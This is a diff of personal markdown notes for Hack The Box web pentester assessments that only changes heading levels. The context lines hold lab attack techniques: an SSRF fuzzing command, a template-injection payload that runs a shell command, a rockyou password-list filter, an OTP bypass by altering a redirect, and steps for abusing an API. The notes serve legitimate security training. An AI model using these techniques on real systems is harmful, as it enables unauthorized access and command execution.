@@ -1,5 +1,5 @@
 
-#### HTB Web Pentester Skills Assessments to Do or Re-do 
+## HTB Web Pentester Skills Assessments to Do or Re-do 
 
 - Web proxies 
 - Info gathering 
@@ -20,7 +20,7 @@
 
 ---- 
 
-#### Fuzzing 
+### Fuzzing 
 
 ```bash
 ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://{{IP}}/FUZZ -e .php,.html,.txt,.bak,.js -v -recursion 
@@ -34,7 +34,7 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://hidden.fu
 
 ---- 
 
-#### Server side attacks 
+### Server side attacks 
 
 ```bash 
 ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-small-words.txt -u {{IP}} -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "api=http://127.0.0.1/FUZZ.php" -fr "Server at 127.0.0.1 Port 80" # Check pages 
@@ -47,7 +47,7 @@ Or `{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read(
 
 ---- 
 
-#### Authentication 
+### Authentication 
 
 ```bash
 grep '[[:upper:]]' rockyou.txt | grep '[[:lower:]]' | grep '[[:digit:]]' | grep -E '.{12}' > sa.txt
@@ -60,7 +60,7 @@ At OTP page force open /profile.php then use Burp to change *302 Found* => **200
 
 ---- 
 
-#### API attacks 
+### API attacks 
 
 First log in and call `GET /api/v2/suppliers` to get list of emails. 
 Observe that `{{API}}/security-question-answers` only asks for email & colour. 
